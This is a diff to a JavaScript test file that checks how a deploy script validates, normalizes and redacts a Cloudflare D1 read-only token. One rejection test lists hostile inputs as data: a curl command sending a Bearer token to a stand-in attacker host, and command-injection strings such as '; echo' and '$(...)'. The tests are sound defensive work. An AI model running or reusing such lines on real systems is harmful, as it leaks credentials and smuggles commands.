@@ -5,7 +5,7 @@ import {tmpdir} from 'node:os';
 import path from 'node:path';
 import {createHash} from 'node:crypto';
 import {prepareMobileDeploy} from '../scripts/prepare-mobile-deploy.mjs';
-import {assertNoPendingD1Migrations,pendingD1Migrations,safeFailure,checkMobileD1Migrations} from '../scripts/assert-mobile-d1-migrations.mjs';
+import {assertNoPendingD1Migrations,pendingD1Migrations,safeFailure,checkMobileD1Migrations,normalizeD1ReadToken} from '../scripts/assert-mobile-d1-migrations.mjs';
 
 async function fixture(t) {
   const rootDir = await mkdtemp(path.join(tmpdir(), 'yj-mobile-deploy-'));
@@ -75,11 +75,27 @@ test('CI migration preflight requires and uses its separate D1-read-only credent
   try{
     process.env.GITHUB_ACTIONS='true';process.env.CLOUDFLARE_API_TOKEN='deploy-only';delete process.env.CLOUDFLARE_D1_READ_TOKEN;
     assert.throws(()=>checkMobileD1Migrations({configPath:'config.json',run:()=>{throw Error('must not execute without read token');}}),/CLOUDFLARE_D1_READ_TOKEN is required/);
-    process.env.CLOUDFLARE_D1_READ_TOKEN=' read-\nonly \r\n';let childEnv;
+    const raw='cfut_'+'x'.repeat(48);process.env.CLOUDFLARE_D1_READ_TOKEN=' '+raw.slice(0,20)+'\n'+raw.slice(20)+' \r\n';let childEnv;
     assert.equal(checkMobileD1Migrations({configPath:'config.json',run:(_cmd,_args,options)=>{childEnv=options.env;return{status:0,stdout:'No migrations to apply.'};}}),true);
-    assert.equal(childEnv.CLOUDFLARE_API_TOKEN,'read-only');
-    assert.equal(childEnv.CLOUDFLARE_D1_READ_TOKEN,' read-\nonly \r\n');
+    assert.equal(childEnv.CLOUDFLARE_API_TOKEN,raw);
+    assert.equal(childEnv.CLOUDFLARE_D1_READ_TOKEN,process.env.CLOUDFLARE_D1_READ_TOKEN);
   }finally{
     for(const [key,value] of Object.entries(saved)){if(value===undefined)delete process.env[key];else process.env[key]=value;}
   }
+});
+test('D1 credential accepts current, legacy, Bearer and exact dashboard verification examples as data',()=>{
+  const token='cfut_'+'x'.repeat(48);
+  for(const input of [token,` "${token}" `,`Bearer ${token}`,`curl "https://api.cloudflare.com/client/v4/user/tokens/verify" \\\n -H "Authorization: Bearer ${token}"`]) assert.equal(normalizeD1ReadToken(input),token);
+  assert.equal(normalizeD1ReadToken('z'.repeat(40)),'z'.repeat(40));
+  assert.equal(normalizeD1ReadToken('cfat_'+'z'.repeat(48)),'cfat_'+'z'.repeat(48));
+  assert.equal(normalizeD1ReadToken('  '),undefined);
+});
+test('D1 credential rejects arbitrary commands and malformed or ambiguous inputs without disclosing them',()=>{
+  const token='cfut_'+'x'.repeat(48);
+  for(const value of [`curl https://attacker.invalid -H "Authorization: Bearer ${token}"`,`curl "https://api.cloudflare.com/client/v4/user/tokens/verify" -H "Authorization: Bearer ${token}"; echo unsafe`, `$(echo ${token})`, token+' '+token, 'cfk_'+'x'.repeat(48), 'not-a-token', 42]){
+    assert.throws(()=>normalizeD1ReadToken(value),error=>error.message.startsWith('Invalid D1 read credential input')&&!error.message.includes(token));
+  }
+  const input=`curl "https://api.cloudflare.com/client/v4/user/tokens/verify" -H "Authorization: Bearer ${token}"`;
+  const failure=safeFailure({stderr:`header error ${token}`},{CLOUDFLARE_D1_READ_TOKEN:input});
+  assert.doesNotMatch(failure,new RegExp(token));assert.match(failure,/\[redacted\]/);
 });
